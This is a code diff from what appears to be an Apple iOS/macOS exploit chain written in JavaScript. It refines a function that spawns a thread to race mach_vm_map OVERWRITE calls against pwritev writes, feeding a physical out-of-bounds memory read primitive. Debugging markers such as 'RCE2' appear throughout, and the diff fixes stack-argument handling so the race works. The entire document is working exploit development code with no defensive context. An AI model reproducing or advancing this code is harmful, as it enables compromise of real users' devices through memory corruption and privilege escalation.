@@ -886,27 +886,35 @@
   // The thread runs: nanosleep(500us) → mach_vm_map(OVERWRITE) → return
   // Returns the pthread_t for joining.
   function spawn_overwrite_thread(mo, mo_offset) {
+    uwrite64(_marker_surface + 0x3F28n, 0x5350310000000000n); // "SP1\0" — enter spawn_overwrite_thread
     let control_stack_size = 8n * 0x4000n;
     let data_stack_size = 8n * 0x4000n;
     let control_stack = tcall_create_stack(control_stack_size);
+    if (!control_stack) { LOG("[-] control_stack alloc failed"); return 0n; }
     let data_stack = tcall_create_stack(data_stack_size);
+    if (!data_stack) { LOG("[-] data_stack alloc failed"); return 0n; }
     tcall_setup_control_stack(control_stack);
     tcall_setup_data_stack(data_stack);
+    uwrite64(_marker_surface + 0x3F28n, 0x5350320000000000n); // "SP2\0" — stacks ready
     let attr = calloc(1n, 64n);
     pthread_attr_init(attr);
     pthread_attr_setstacksize(attr, control_stack_size);
     pthread_attr_setstackaddr(attr, control_stack.current);
     tcall_adjust_control_stack(control_stack);
     tcall_init_call(control_stack);
+    uwrite64(_marker_surface + 0x3F28n, 0x5350330000000000n); // "SP3\0" — init_call done
     // Call 1: nanosleep(500us) — brief delay before OVERWRITE
     tcall_insert_call(control_stack, data_stack, false, func_resolve("nanosleep"),
       rqtp, 0n, 0n, 0n, 0n, 0n, 0n, 0n
     );
+    uwrite64(_marker_surface + 0x3F28n, 0x5350340000000000n); // "SP4\0" — nanosleep inserted
     // Call 2: mach_vm_map(OVERWRITE with MO) — remap pc_address with memory object
     // Stack args: [sp+0]=cur_prot|max_prot<<32, [sp+8]=inheritance
+    // MUST write stack args at data_stack.current BEFORE tcall_insert_call,
+    // because tcall_insert_call captures data_stack.current as sp.
+    // ARM64 expects stack args at [sp+0], [sp+8], so sp must point TO the args.
     uwrite64(data_stack.current, VM_PROT_DEFAULT | (VM_PROT_DEFAULT << 32n));
     uwrite64(data_stack.current + 8n, VM_INHERIT_NONE);
-    data_stack.current += 16n;
     tcall_insert_call(control_stack, data_stack, true, MACH_VM_MAP,
       mach_task_self(),                     // x0: target_task
       get_bigint_addr(pc_address),          // x1: *address
@@ -917,7 +925,12 @@
       mo_offset,                            // x6: offset
       0n                                    // x7: copy
     );
-    return tcall_create_thread(attr);
+    uwrite64(_marker_surface + 0x3F28n, 0x5350350000000000n); // "SP5\0" — mach_vm_map inserted
+    // Write tcall_DG value to marker for diagnostics
+    uwrite64(_marker_surface + 0x3F30n, tcall_DG);
+    let thread = tcall_create_thread(attr);
+    uwrite64(_marker_surface + 0x3F28n, 0x5350360000000000n); // "SP6\0" — thread created
+    return thread;
   }
 
   function physical_oob_read_mo(mo, mo_offset, size, offset, buffer) {
@@ -932,6 +945,11 @@
       uwrite64(_marker_surface + 0x3F20n, try_idx);
       // Spawn tcall thread: nanosleep → mach_vm_map(OVERWRITE with MO)
       let race_thread = spawn_overwrite_thread(mo, mo_offset);
+      if (race_thread == 0n) {
+        LOG("[-] spawn_overwrite_thread returned 0, skip");
+        continue;
+      }
+      uwrite64(_marker_surface + 0x3F18n, 0x5243453200000000n + try_idx); // "RCE2"+try_idx
       // Main thread writes to file pages (VFS race with thread's OVERWRITE)
       let w = pwritev(read_fd, iov, 1n, 0x3f00n);
       // Wait for tcall thread to finish mach_vm_map
